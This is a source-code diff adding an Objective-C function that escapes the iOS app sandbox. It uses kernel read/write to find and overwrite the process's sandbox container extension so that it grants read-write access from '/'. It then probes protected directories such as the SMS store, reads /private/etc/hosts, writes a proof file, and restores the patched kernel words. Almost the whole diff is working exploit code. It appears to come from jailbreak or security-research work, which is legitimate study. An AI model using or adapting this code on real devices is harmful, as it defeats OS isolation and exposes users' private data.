@@ -8,6 +8,7 @@
 #import <dirent.h>
 #import <mach-o/loader.h>
 #import <fcntl.h>
+#import <sys/stat.h>
 #import <errno.h>
 #include <sys/stat.h>
 #include <sys/types.h>
@@ -1312,6 +1313,300 @@ cleanup:
         RCLog(logger, @"RC DUO FAIL error=%@", operationError.localizedDescription ?: @"unknown");
     }
     return success;
+}
+
+
+// Pure-KRW sandbox extension patch (CrazyMind90 technique). Every struct offset
+// is discovered and cross-checked from live kernel memory before any write, and
+// all touched words are restored after testing.
+static BOOL SBKReadPtr(uint64_t addr, uint64_t* outAcc, uint64_t* outRaw) {
+    uint64_t raw = 0;
+    if (krw_kreadbuf(addr, &raw, 8) != KRWStatusOK || !raw) return NO;
+    uint64_t acc = RCDemoPointerForAccess(raw);
+    if (!RCDemoKernelPointer(acc)) return NO;
+    if (outAcc) *outAcc = acc;
+    if (outRaw) *outRaw = raw;
+    return YES;
+}
+
+static BOOL SBKReadClassName(uint64_t clsRaw, char* out, size_t outSize) {
+    if (!clsRaw || !out || outSize < 64) return NO;
+    uint64_t clsAcc = RCDemoPointerForAccess(clsRaw);
+    if (!RCDemoKernelPointer(clsAcc)) return NO;
+    char buf[128] = {0};
+    if (krw_kreadbuf(clsAcc, buf, 96) != KRWStatusOK) return NO;
+    size_t n = strnlen(buf, sizeof(buf));
+    if (n < 10 || n >= 96 || strncmp(buf, "com.apple.", 10) != 0) return NO;
+    for (size_t i = 0; i < n; ++i) {
+        if ((unsigned char)buf[i] < 0x20 || (unsigned char)buf[i] > 0x7e) return NO;
+    }
+    strlcpy(out, buf, outSize);
+    return YES;
+}
+
+static uint64_t SBKFindContainerNode(uint64_t esAcc, krw_log_block_t logger, uint64_t* outRawBucket, int* outBucketIdx) {
+    for (int bi = 0; bi < 9; ++bi) {
+        uint64_t nodeRaw = 0;
+        if (krw_kreadbuf(esAcc + bi * 8, &nodeRaw, 8) != KRWStatusOK || !nodeRaw) continue;
+        if (outRawBucket) *outRawBucket = nodeRaw;
+        if (outBucketIdx) *outBucketIdx = bi;
+        uint64_t nodeAcc = RCDemoPointerForAccess(nodeRaw);
+        for (int hop = 0; hop < 32 && RCDemoKernelPointer(nodeAcc); ++hop) {
+            uint64_t clsRaw = 0;
+            char name[128] = {0};
+            if (krw_kreadbuf(nodeAcc + 0x10, &clsRaw, 8) == KRWStatusOK && SBKReadClassName(clsRaw, name, sizeof(name))) {
+                if (logger) RCLog(logger, @"SBK BUCKET[%d] node=0x%llx class=%s", bi, nodeAcc, name);
+                if (strcmp(name, "com.apple.sandbox.container") == 0) return nodeRaw;
+            }
+            uint64_t nextRaw = 0;
+            if (krw_kreadbuf(nodeAcc, &nextRaw, 8) != KRWStatusOK || !nextRaw) break;
+            nodeAcc = RCDemoPointerForAccess(nextRaw);
+        }
+    }
+    return 0;
+}
+
+BOOL krw_duo_patch_sbx_krw(krw_log_block_t logger, NSError** error) {
+    typedef int (*SBCheckFn)(pid_t, const char*, int, ...);
+    SBCheckFn sbCheckFn = (SBCheckFn)dlsym(RTLD_DEFAULT, "sandbox_check");
+    if (!sbCheckFn) return RCFail(error, 300, @"sandbox_check symbol unavailable");
+    int sbCallResult = 0; (void)sbCallResult;
+    uint64_t selfProc = 0, procRO = 0;
+    if (!RCDemoResolveProcByPID(getpid(), &selfProc) || !selfProc) return RCFail(error, 301, @"could not resolve self proc");
+    if (!SBKReadPtr(selfProc + 0x18, &procRO, NULL)) return RCFail(error, 302, @"could not read proc_ro");
+
+    uid_t uid = getuid();
+    uint64_t ucredAcc = 0;
+    int pucredOff = -1;
+    for (int poff = 0x10; poff <= 0x38; poff += 8) {
+        uint64_t cand = 0;
+        if (!SBKReadPtr(procRO + poff, &cand, NULL)) continue;
+        uint8_t ub[0xD0] = {0};
+        if (krw_kreadbuf(cand, ub, sizeof(ub)) != KRWStatusOK) continue;
+        for (int uo = 0; uo + 20 <= (int)sizeof(ub); uo += 4) {
+            uint32_t a, b, c, ng;
+            memcpy(&a, ub + uo, 4);
+            memcpy(&b, ub + uo + 4, 4);
+            memcpy(&c, ub + uo + 8, 4);
+            memcpy(&ng, ub + uo + 12, 4);
+            if (a == uid && b == uid && c == uid && ng < 256) {
+                ucredAcc = cand;
+                pucredOff = poff;
+                break;
+            }
+        }
+        if (ucredAcc) break;
+    }
+    if (!ucredAcc) return RCFail(error, 303, @"ucred fingerprint not found in proc_ro");
+    RCLog(logger, @"SBK FOUND ucred=0x%llx p_ucred_off=0x%x uid=%u", ucredAcc, pucredOff, uid);
+
+    uint64_t labelAcc = 0, sbxAcc = 0, esAcc = 0;
+    int crLabelOff = -1, sbxSlot = -1, extSetOff = -1;
+    for (int lo = 0x30; lo <= 0xC8 && !esAcc; lo += 8) {
+        uint64_t lAcc = 0;
+        if (!SBKReadPtr(ucredAcc + lo, &lAcc, NULL)) continue;
+        for (int slot = 0; slot < 12 && !esAcc; ++slot) {
+            uint64_t sAcc = 0;
+            if (!SBKReadPtr(lAcc + slot * 8, &sAcc, NULL)) continue;
+            for (int eo = 8; eo <= 0x18; eo += 8) {
+                uint64_t eAcc = 0;
+                if (!SBKReadPtr(sAcc + eo, &eAcc, NULL)) continue;
+                uint64_t tmpEs = eAcc;
+                int foundClasses = 0;
+                for (int bi = 0; bi < 9; ++bi) {
+                    uint64_t nRaw = 0;
+                    if (krw_kreadbuf(tmpEs + bi * 8, &nRaw, 8) != KRWStatusOK || !nRaw) continue;
+                    uint64_t nAcc = RCDemoPointerForAccess(nRaw);
+                    for (int hop = 0; hop < 8 && RCDemoKernelPointer(nAcc); ++hop) {
+                        uint64_t cr = 0;
+                        char nm[128] = {0};
+                        if (krw_kreadbuf(nAcc + 0x10, &cr, 8) == KRWStatusOK && SBKReadClassName(cr, nm, sizeof(nm))) foundClasses++;
+                        uint64_t nx = 0;
+                        if (krw_kreadbuf(nAcc, &nx, 8) != KRWStatusOK || !nx) break;
+                        nAcc = RCDemoPointerForAccess(nx);
+                    }
+                }
+                if (foundClasses > 0) {
+                    labelAcc = lAcc; sbxAcc = sAcc; esAcc = tmpEs;
+                    crLabelOff = lo; sbxSlot = slot; extSetOff = eo;
+                    RCLog(logger, @"SBK VERIFIED label=0x%llx sbx=0x%llx es=0x%llx cr_label_off=0x%x sbx_slot=%d ext_set_off=0x%x classes=%d",
+                          labelAcc, sbxAcc, esAcc, crLabelOff, sbxSlot, extSetOff, foundClasses);
+                    break;
+                }
+            }
+        }
+    }
+    if (!esAcc) return RCFail(error, 304, @"sandbox label / extension_set chain not verified");
+
+    uint64_t rawBucket0 = 0;
+    int bIdx = -1;
+    uint64_t contNodeRaw = SBKFindContainerNode(esAcc, logger, &rawBucket0, &bIdx);
+    if (!contNodeRaw) return RCFail(error, 305, @"com.apple.sandbox.container node not found in our label");
+    RCLog(logger, @"SBK CONTAINER node found in bucket %d raw=0x%llx", bIdx, contNodeRaw);
+    uint64_t contNodeAcc = RCDemoPointerForAccess(contNodeRaw);
+
+    uint64_t extRaw = 0, extAcc = 0;
+    if (!SBKReadPtr(contNodeAcc + 8, &extAcc, &extRaw) || !extAcc) return RCFail(error, 306, @"container extension head missing");
+    uint8_t extBuf[0x80] = {0};
+    if (krw_kreadbuf(extAcc, extBuf, sizeof(extBuf)) != KRWStatusOK) return RCFail(error, 307, @"container extension read failed");
+
+    uint64_t dataPtrRaw = 0, dataPtrAcc = 0, pathLenOff = 0;
+    char pathStr[256] = {0};
+    for (int doff = 0x30; doff <= 0x50; doff += 8) {
+        uint64_t dRaw = 0, plen = 0;
+        memcpy(&dRaw, extBuf + doff, 8);
+        memcpy(&plen, extBuf + doff + 8, 8);
+        uint64_t dAcc = RCDemoPointerForAccess(dRaw);
+        if (!RCDemoKernelPointer(dAcc)) continue;
+        char ps[256] = {0};
+        if (krw_kreadbuf(dAcc, ps, 256) != KRWStatusOK) continue;
+        size_t sl = strnlen(ps, 250);
+        if (ps[0] == '/' && sl >= 10 && sl == plen) {
+            dataPtrRaw = dRaw; dataPtrAcc = dAcc; pathLenOff = (uint64_t)(doff + 8);
+            memcpy(pathStr, ps, sizeof(pathStr));
+            break;
+        }
+    }
+    if (!dataPtrAcc) return RCFail(error, 308, @"extension data_ptr / path_len offsets not found");
+    RCLog(logger, @"SBK EXT path_ptr_off=0x%llx path_len_off=0x%llx path=%s", pathLenOff - 8, pathLenOff, pathStr);
+
+    struct stat stPath = {0};
+    stat(pathStr, &stPath);
+    uint64_t stInoOff = pathLenOff + 16;
+    uint32_t stDevOff = (uint32_t)(pathLenOff + 12);
+    uint64_t candIno = 0;
+    memcpy(&candIno, extBuf + stInoOff, 8);
+    if (stPath.st_ino && candIno != (uint64_t)stPath.st_ino) {
+        for (int io = (int)pathLenOff + 8; io <= (int)pathLenOff + 32; io += 4) {
+            uint64_t v = 0;
+            memcpy(&v, extBuf + io, 8);
+            if (v == (uint64_t)stPath.st_ino) { stInoOff = (uint64_t)io; stDevOff = (uint32_t)(io - 4); break; }
+        }
+    }
+
+    DIR* bd = opendir("/private/var/mobile/Library");
+    BOOL baselineVarOpen = bd != NULL;
+    if (bd) closedir(bd);
+    int baselineSbRead = sbCheckFn(getpid(), "file-read-data", 1, "/private/var");
+    RCLog(logger, @"SBK BASELINE opendir(/private/var/mobile/Library)=%s sandbox_check(read /private/var)=%d", baselineVarOpen ? "ALLOWED" : "DENIED", baselineSbRead);
+
+    uint64_t origPathQ[5] = {0};
+    for (int k = 0; k < 5; ++k) krw_kreadbuf(dataPtrAcc + k * 8, &origPathQ[k], 8);
+    uint64_t origClsRaw = 0, origPlenRaw = 0, origMetaRaw = 0, origInoRaw = 0, origBucket0Raw = 0;
+    krw_kreadbuf(contNodeAcc + 0x10, &origClsRaw, 8);
+    krw_kreadbuf(extAcc + pathLenOff, &origPlenRaw, 8);
+    krw_kreadbuf(extAcc + pathLenOff + 8, &origMetaRaw, 8);
+    krw_kreadbuf(extAcc + stInoOff, &origInoRaw, 8);
+    krw_kreadbuf(esAcc + 0, &origBucket0Raw, 8);
+
+    struct stat stRoot = {0};
+    stat("/", &stRoot);
+
+    uint8_t patchPath[40] = {0};
+    patchPath[0] = '/';
+    patchPath[1] = '\0';
+    memcpy(patchPath + 2, "com.apple.app-sandbox.read-write", 33);
+    uint64_t patchQ[5] = {0};
+    memcpy(patchQ, patchPath, sizeof(patchQ));
+
+    uint64_t newClsRaw = (dataPtrRaw + 2);
+    if ((dataPtrRaw & 0xff00000000000000ULL) != (origClsRaw & 0xff00000000000000ULL)) {
+        newClsRaw = (origClsRaw & 0xff00000000000000ULL) | (RCDemoPointerForAccess(dataPtrRaw) + 2);
+    }
+    uint64_t metaVal = (origMetaRaw & 0xffffffff0000ffffULL) | 1ULL | (2ULL << 8);
+    metaVal = (metaVal & 0x00000000ffffffffULL) | ((uint64_t)(uint32_t)stRoot.st_dev << 32);
+
+    BOOL writeOk = YES;
+    writeOk = writeOk && (krw_kwrite64(dataPtrAcc + 0, patchQ[0]) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(dataPtrAcc + 8, patchQ[1]) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(dataPtrAcc + 16, patchQ[2]) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(dataPtrAcc + 24, patchQ[3]) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(dataPtrAcc + 32, patchQ[4]) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(contNodeAcc + 0x10, newClsRaw) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(extAcc + pathLenOff, 1) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(extAcc + pathLenOff + 8, metaVal) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(extAcc + stInoOff, (uint64_t)stRoot.st_ino) == KRWStatusOK);
+    writeOk = writeOk && (krw_kwrite64(esAcc + 0, contNodeRaw) == KRWStatusOK);
+    RCLog(logger, @"SBK PATCH writes_ok=%d applied", writeOk);
+
+    NSMutableString* report = [NSMutableString stringWithFormat:@"SBX-KRW pure kernel memory patch\nwrites_ok=%d\n", writeOk];
+    int sbReadAfter = sbCheckFn(getpid(), "file-read-data", 1, "/private/var");
+    int sbWriteAfter = sbCheckFn(getpid(), "file-write-data", 1, "/private/var");
+    RCLog(logger, @"SBK AFTER sandbox_check(read /private/var)=%d write=%d", sbReadAfter, sbWriteAfter);
+
+    const char* testDirs[] = {"/private/var", "/private/var/mobile/Library", "/private/var/mobile/Library/SMS", "/private/var/db"};
+    int dirsOpened = 0;
+    for (int i = 0; i < 4; ++i) {
+        DIR* d = opendir(testDirs[i]);
+        if (d) {
+            dirsOpened++;
+            NSMutableString* names = [NSMutableString string];
+            int cnt = 0;
+            struct dirent* ent = NULL;
+            while ((ent = readdir(d)) != NULL && cnt < 10) {
+                if (ent->d_name[0] == '.') continue;
+                if (cnt < 8) [names appendFormat:@"%s, ", ent->d_name];
+                cnt++;
+            }
+            closedir(d);
+            RCLog(logger, @"SBK DIR %s OK sample_count=%d names=[%s]", testDirs[i], cnt, names.UTF8String);
+            [report appendFormat:@"DIR %s: OK names=[%s]\n", testDirs[i], names.UTF8String];
+        } else {
+            int e = errno;
+            RCLog(logger, @"SBK DIR %s FAIL errno=%d (%s)", testDirs[i], e, strerror(e));
+            [report appendFormat:@"DIR %s: FAIL errno=%d\n", testDirs[i], e];
+        }
+    }
+
+    int fd = open("/private/etc/hosts", O_RDONLY);
+    if (fd >= 0) {
+        char fb[128] = {0};
+        ssize_t r = read(fd, fb, 120);
+        close(fd);
+        RCLog(logger, @"SBK FILE READ /private/etc/hosts OK bytes=%lld first=%.40s", (long long)r, fb);
+        [report appendFormat:@"READ /private/etc/hosts OK (%lld bytes)\n", (long long)r];
+    } else {
+        RCLog(logger, @"SBK FILE READ /private/etc/hosts FAIL errno=%d", errno);
+    }
+
+    int writeProof = 0;
+    const char* wp = "/private/var/mobile/Library/Terminus_sbx_rw_proof.tmp";
+    int wfd = open(wp, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (wfd >= 0) {
+        ssize_t w = write(wfd, "krw sandbox escape\n", 18);
+        close(wfd);
+        unlink(wp);
+        writeProof = (w > 0) ? 1 : 0;
+        RCLog(logger, @"SBK WRITE %s OK bytes=%lld (unlinked)", wp, (long long)w);
+        [report appendString:@"WRITE /private/var/mobile/Library: OK\n"];
+    } else {
+        RCLog(logger, @"SBK WRITE %s FAIL errno=%d (%s)", wp, errno, strerror(errno));
+        [report appendFormat:@"WRITE /private/var/mobile/Library: FAIL errno=%d\n", errno];
+    }
+
+    BOOL restoreOk = YES;
+    restoreOk = restoreOk && (krw_kwrite64(dataPtrAcc + 0, origPathQ[0]) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(dataPtrAcc + 8, origPathQ[1]) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(dataPtrAcc + 16, origPathQ[2]) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(dataPtrAcc + 24, origPathQ[3]) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(dataPtrAcc + 32, origPathQ[4]) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(contNodeAcc + 0x10, origClsRaw) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(extAcc + pathLenOff, origPlenRaw) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(extAcc + pathLenOff + 8, origMetaRaw) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(extAcc + stInoOff, origInoRaw) == KRWStatusOK);
+    restoreOk = restoreOk && (krw_kwrite64(esAcc + 0, origBucket0Raw) == KRWStatusOK);
+    RCLog(logger, @"SBK RESTORE ok=%d", restoreOk);
+
+    int sbReadRestored = sbCheckFn(getpid(), "file-read-data", 1, "/private/var");
+    RCLog(logger, @"SBK POST-RESTORE sandbox_check(read /private/var)=%d (baseline was %d)", sbReadRestored, baselineSbRead);
+
+    NSString* docPath = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    if (docPath) [[report copy] writeToFile:[docPath stringByAppendingPathComponent:@"sbx_krw_proof.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
+
+    BOOL passed = writeOk && restoreOk && (dirsOpened > 0 || writeProof) && !baselineVarOpen;
+    if (!passed) return RCFail(error, 309, [NSString stringWithFormat:@"SBX-KRW patch verification incomplete writeOk=%d dirs=%d writeProof=%d baselineOpen=%d", writeOk, dirsOpened, writeProof, baselineVarOpen]);
+    RCLog(logger, @"SBK PURE KRW SANDBOX ESCAPE VERIFIED");
+    return YES;
 }
 
 static BOOL RCDuoRunOneTarget(const char* targetName, BOOL runOverlay, BOOL runSbx, krw_log_block_t logger, NSError** error) {
